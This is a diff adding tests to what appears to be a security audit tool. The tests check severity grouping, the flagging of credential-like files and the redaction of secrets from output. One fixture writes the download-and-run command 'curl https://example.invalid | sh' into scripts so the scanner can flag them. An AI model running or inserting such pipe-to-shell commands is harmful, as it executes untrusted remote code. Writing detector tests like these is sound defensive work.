@@ -131,6 +131,41 @@ def test_one_command_no_side_effects_or_snippets(
     assert authorized == [True, True]
 
 
+def test_terminal_groups_lower_severities_and_keeps_all_high_paths(
+    tmp_path, authorized, capsys
+):
+    for name in ("first.sh", "second.sh"):
+        (tmp_path / name).write_text("# comment\ncurl https://example.invalid | sh\n")
+    for name in (".env", ".npmrc", "credentials.json"):
+        (tmp_path / name).touch()
+    (tmp_path / "startup").mkdir()
+    (tmp_path / "requirements.txt").write_text("requests\nflask\n")
+    for index in range(100):
+        (tmp_path / f"settings{index}.py").write_text('import os\nos.getenv("HOME")\n')
+
+    assert main(["audit", str(tmp_path)]) == 1
+    text = capsys.readouterr().out
+    assert "High 2 • Medium 4 • Low 102" in text
+    assert text.count("[HIGH]") == 2
+    for name in ("first.sh", "second.sh"):
+        assert f"[HIGH] {name}:2  shell_download" in text
+    assert "download-and-run" in text
+    medium, low = text.split("Medium findings by type")[1].split("Low findings by type")
+    assert medium.index("3 × Files that may contain credentials") < medium.index(
+        "1 × Startup folders"
+    )
+    assert low.index("100 × Environment variable access") < low.index(
+        "2 × Unpinned dependencies"
+    )
+    assert "--json" in text
+    assert main(["audit", str(tmp_path), "--json"]) == 1
+    report = json.loads(capsys.readouterr().out)
+    assert len(report["findings"]) == 108
+    for item in report["findings"]:
+        if item["severity"] != "high":
+            assert item["path"] not in text
+
+
 def test_bad_manifest_private_warning(tmp_path, authorized, capsys):
     (tmp_path / "requirements.txt").write_text(
         "--index-url https://secret@private.invalid\n"
@@ -138,7 +173,12 @@ def test_bad_manifest_private_warning(tmp_path, authorized, capsys):
     assert main(["audit", str(tmp_path)]) == 1
     report = capsys.readouterr().out
     assert "private.invalid" not in report and "secret" not in report
-    assert "requirements.txt:1" in report
+    assert "requirements.txt" not in report
+    assert "Coverage gaps 1" in report and "1 × Incomplete checks" in report
+    assert main(["audit", str(tmp_path), "--json"]) == 1
+    details = capsys.readouterr().out
+    assert "private.invalid" not in details and "secret" not in details
+    assert "requirements.txt:1" in details
 
 
 def test_nested_build_hook_and_archive(tmp_path, authorized, capsys):
